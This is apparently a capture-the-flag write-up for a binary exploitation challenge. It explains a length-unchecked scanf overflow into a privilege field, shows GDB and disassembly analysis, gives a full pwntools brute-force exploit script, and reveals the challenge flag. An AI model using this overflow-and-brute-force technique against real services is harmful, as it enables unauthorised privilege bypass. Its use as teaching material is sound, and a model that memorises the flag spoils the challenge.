@@ -1,0 +1,315 @@
+# PowerAdmin
+
+**Challenge:** PowerAdmin
+**Category:** PWN / Binary Exploitation
+**Flag:** `DDC{s0_much_p0w3rrrrrrr_13lkjdf}`
+
+---
+
+## 1. First look — what does this program do?
+
+When you run the challenge binary, it presents a simple menu-driven user management system:
+
+```
+#########################
+#       Welcome!        #
+#########################
+Enter username: alice
+Hello alice!
+
+What would you like to do?
+ 1. Update username
+ 2. Print user details
+ 3. Print flag
+ 4. Quit
+Enter choice:
+```
+
+Option 3 ("Print flag") is the goal — but when you select it, you get rejected:
+
+```
+Only an Elevated PowerAdmin is allowed to view the flag.
+```
+
+So there's some kind of privilege check happening. Our job is to figure out how to bypass it.
+
+---
+
+## 2. Understanding the source code
+
+The challenge came with C source code. Let's walk through the important parts.
+
+### The struct
+
+```c
+typedef struct userData {
+    char username[15];
+    char privilege[10];
+} USERDATA;
+```
+
+This is the core data structure. Each user has a 15-byte `username` field and a 10-byte `privilege` field. Together that's 25 bytes — and because both fields are `char` arrays, there's no padding between them. They sit side by side in memory like this:
+
+```
+Offset:  0  1  2  3  4  5  6  7  8  9 10 11 12 13 14 15 16 17 18 19 20 21 22 23 24
+Field:  |------------ username[15] --------------|----------- privilege[10] ---------|
+```
+
+### The admin struct
+
+Inside the `menu()` function, a hardcoded admin struct is created:
+
+```c
+struct userData admin;
+strcpy(admin.username, "PowerAdmin");
+strcpy(admin.privilege, "Elevated");
+```
+
+This is the "golden template" — whatever the user provides must match this exactly.
+
+### The vulnerability — `update_username()`
+
+```c
+void update_username(USERDATA *user) {
+    printf("Enter username: ");
+    scanf("%[^\n]", user->username);
+}
+```
+
+Here's the bug. The `scanf` format `%[^\n]` reads everything until a newline — but it has **no length limit**. The `username` field is only 15 bytes, but `scanf` will happily write 50, 100, or any number of bytes into it.
+
+Since `privilege` sits directly after `username` in memory (no gap, no padding), writing more than 15 bytes into `username` will **overflow into the privilege field**.
+
+### The check
+
+```c
+void check_admin(USERDATA *admin, USERDATA *user) {
+    if (memcmp(admin, user, sizeof(USERDATA)) == 0)
+        print_flag();
+    else
+        printf("Only an Elevated PowerAdmin is allowed to view the flag.\n");
+}
+```
+
+`memcmp` compares **all 25 bytes** of the user struct against the admin struct. Every single byte must match — not just the printable characters, but the null bytes and any uninitialized garbage in between.
+
+---
+
+## 3. The exploit idea
+
+The plan is straightforward: overflow the username input to write exactly 25 bytes that match the admin struct byte-for-byte, filling both `username` and `privilege` in one shot.
+
+The ideal payload would be:
+
+```
+"PowerAdmin" + \x00\x00\x00\x00\x00 + "Elevated" + \x00\x00
+```
+
+That's 10 bytes of "PowerAdmin", 5 null bytes to fill the rest of `username[15]`, then 8 bytes of "Elevated", and 2 null bytes to fill the rest of `privilege[10]`. Total: 25 bytes.
+
+**Key insight:** `scanf("%[^\n]")` reads until newline — it does NOT stop at null bytes. When input is piped (not typed interactively), null bytes flow through just fine. This means we can embed `\x00` bytes in our payload.
+
+---
+
+## 4. First attempt — the null-padded payload
+
+We wrote a pwntools exploit to send exactly this:
+
+```python
+payload  = b"PowerAdmin" + b"\x00" * 5   # username  (15 bytes)
+payload += b"Elevated"   + b"\x00" * 2   # privilege (10 bytes)
+```
+
+**Result:** Failed locally and remotely.
+
+```
+Only an Elevated PowerAdmin is allowed to view the flag.
+```
+
+Something wasn't matching. Time to dig deeper with GDB.
+
+---
+
+## 5. GDB investigation — the uninitialized bytes problem
+
+We attached GDB to the binary and set a breakpoint at `check_admin`, then dumped both structs byte by byte:
+
+```
+gef➤  x/25bx $rdi    ← admin struct
+0x7fffffffd960: 0x50 0x6f 0x77 0x65 0x72 0x41 0x64 0x6d   "PowerAdm"
+0x7fffffffd968: 0x69 0x6e 0x00 0xf7 0xff 0x7f 0x00 0x45   "in" ?? ?? ?? \0 "E"
+0x7fffffffd970: 0x6c 0x65 0x76 0x61 0x74 0x65 0x64 0x00   "levated\0"
+0x7fffffffd978: 0xe8                                        ??
+```
+
+Wait — bytes 11-14 are `f7 ff 7f 00` and byte 24 is `0xe8`. Those aren't zeros!
+
+Our payload had zeros there, but the admin struct has **random garbage**. That's why `memcmp` fails.
+
+### Why does the admin struct have garbage bytes?
+
+This comes down to how the compiler generates code. When the source says:
+
+```c
+strcpy(admin.username, "PowerAdmin");
+strcpy(admin.privilege, "Elevated");
+```
+
+The compiler optimizes this into a few MOV instructions. Looking at the disassembly:
+
+```asm
+movabs rcx, 0x6d64417265776f50   ; writes "PowerAdm" (8 bytes at offset 0)
+mov    DWORD [rax+7], 0x6e696d   ; writes "min\0" (4 bytes at offset 7)
+; Bytes 11-14: NEVER WRITTEN — whatever was on the stack stays
+movabs rcx, 0x6465746176656c45   ; writes "Elevated" (8 bytes at offset 15)
+mov    BYTE [rax+0x8], 0x0       ; writes \0 (1 byte at offset 23)
+; Byte 24: NEVER WRITTEN — whatever was on the stack stays
+```
+
+The `strcpy` only copies up to and including the null terminator. It doesn't zero the remaining bytes in the array. Since `admin` is a local variable on the stack, the bytes the compiler never touches contain whatever was left there from previous function calls — typically fragments of libc return addresses and stack pointers.
+
+### What's in those garbage bytes?
+
+From the GDB dump, the value at offset `0xd918` on the stack is `0x00007ffff7e32dca` — a return address inside libc's `puts` function. The admin struct starts at `0xd920`, and bytes 11-14 of admin (at addresses `0xd92b-0xd92e`) overlap with the upper bytes of that libc pointer left on the stack from the `print_banner()` call. Similarly, byte 24 comes from another pointer.
+
+On x86-64 Linux, all userspace addresses look like `0x00007fXXXXXXXXXX`. So:
+
+- **Byte 13** = `0x7f` — always (the `7f` in the high nibble of any userspace address)
+- **Byte 14** = `0x00` — always (the topmost byte is always zero)
+- **Byte 11** = one of the lower address bytes — changes with ASLR every run
+- **Byte 12** = another address byte — changes with ASLR but within a narrow range
+- **Byte 24** = low byte of a pointer — changes with ASLR
+
+---
+
+## 6. The brute-force strategy
+
+Since we can't predict the exact ASLR values, we need to brute-force them. But we can be smart about it.
+
+### What we know for certain
+
+- Bytes 0-10: `PowerAdmin\0` — fixed
+- Byte 13: `0x7f` — always
+- Byte 14: `0x00` — always
+- Bytes 15-23: `Elevated\0` — fixed
+
+### What we must guess
+
+- **Byte 11**: Any value 0x00-0xff (256 possibilities)
+- **Byte 12**: Likely in range 0xf0-0xff for typical libc mappings (~16 most likely values, 256 total)
+- **Byte 24**: 8-byte aligned pointer → low byte is a multiple of 8 (32 most likely values, 256 total)
+
+### Pipelining: 256 attempts per connection
+
+The menu loop lets us try option 1 (update username) followed by option 3 (check admin) as many times as we want within a single connection. And since the admin struct doesn't change within a connection (same process = same stack = same garbage), we can pipeline **256 attempts per connection** — one for each possible value of byte 11.
+
+For each connection we:
+1. Send "test" as the initial username
+2. For b11 in 0x00..0xff: send "1\n" + 25-byte payload + "\n" + "3\n"
+3. Send "4\n" to quit
+4. Read all output and search for "Here's your flag"
+
+This makes each connection try 256 payloads in about 1-2 seconds.
+
+### Outer loop priority
+
+We iterate (byte12, byte24) combinations, most likely first:
+
+- **Wave 1** (high priority): byte12 ∈ {0xff..0xf0}, byte24 ∈ {0x00, 0x08, 0x10, ..., 0xf8}
+  → 16 × 32 = 512 connections × 256 inner = 131,072 combinations
+- **Wave 2** (expand byte12): all 256 values of byte12, aligned byte24
+  → 256 × 32 = 8,192 connections
+- **Wave 3** (full search): all × all = 65,536 connections
+
+---
+
+## 7. The exploit code
+
+```python
+#!/usr/bin/env python3
+from pwn import *
+
+REMOTE = ("poweradmin.cfire", 1337)
+
+def build_payload(b11, b12, b24):
+    return (
+        b"PowerAdmin\x00"
+        + bytes([b11, b12, 0x7f, 0x00])
+        + b"Elevated\x00"
+        + bytes([b24])
+    )
+
+def try_batch(b12, b24):
+    p = remote(*REMOTE)
+    stream = b"test\n"
+    for b11 in range(256):
+        payload = build_payload(b11, b12, b24)
+        stream += b"1\n" + payload + b"\n" + b"3\n"
+    stream += b"4\n"
+
+    p.recvuntil(b"Enter username: ")
+    p.send(stream)
+    result = p.recvall(timeout=18)
+    p.close()
+
+    if b"Here's your flag" in result:
+        idx = result.find(b"Here's your flag")
+        end = result.find(b"\n", idx)
+        return True, result[idx:end].decode()
+    return False, None
+
+# ... iterate (b12, b24) combinations, most likely first ...
+```
+
+---
+
+## 8. The winning run
+
+```
+[*] Wave 2: all b12 x aligned b24: 8192 connections
+[*]   [2353/8192] b12=0xcf b24=0x48 (total connections: 2865)
+[+] FLAG FOUND after 2865 connections!
+[+] Winning: b12=0xcf b24=0x48
+[+] Here's your flag: DDC{s0_much_p0w3rrrrrrr_13lkjdf}
+```
+
+The winning admin struct on the server had these garbage bytes:
+- Byte 11: some value between 0x00-0xff (found by inner loop)
+- Byte 12: `0xcf`
+- Byte 24: `0x48`
+
+With 2,865 connections × 256 attempts each, we tried roughly 733,440 combinations before finding the match. The entire brute-force took under 2 hours.
+
+---
+
+## 9. Key takeaways
+
+### For beginners
+
+1. **Buffer overflows** happen when a program writes more data than a buffer can hold. Here, `scanf` had no length limit on a 15-byte buffer.
+
+2. **Struct layout matters.** In C, struct fields are stored contiguously in memory. Overflowing one field writes into the next.
+
+3. **`memcmp` compares raw bytes**, not strings. It doesn't stop at null bytes — it checks every single byte in the range. This means uninitialized bytes matter.
+
+4. **Local variables on the stack are NOT zeroed.** They contain whatever was in that memory before. This is a common source of bugs and security issues.
+
+5. **ASLR** (Address Space Layout Randomization) randomizes where libraries and the stack are loaded in memory, making the garbage bytes unpredictable — but not impossible to brute-force.
+
+### The intended vs actual difficulty
+
+This challenge was likely designed to be solved with simple null-byte padding (assuming the server binary was compiled with `-ftrivial-auto-var-init=zero`, which makes gcc zero all local variables). However, the Arch Linux Docker container used for deployment compiled the binary without this flag, introducing the uninitialized bytes problem and turning a straightforward overflow into a brute-force challenge.
+
+### Alternative approaches we considered
+
+- **Leaking the garbage bytes** via the `printf("Hello %s!")` output — but printf stops at null bytes, so the leak terminates before reaching the interesting bytes
+- **Building the Docker locally** to check if the server binary uses zero-init — this would have been the fastest diagnostic step
+- **Using the provided Dockerfile** to determine the exact libc version and predict the residue bytes deterministically — possible but the brute-force was simpler
+
+---
+
+## 10. Files
+
+- `solve.py` — The final pipelined brute-force exploit
+- `challenge` / `challenge_patched` — The challenge binary
+- `Dockerfile` — Server deployment configuration (Arch Linux + socat)
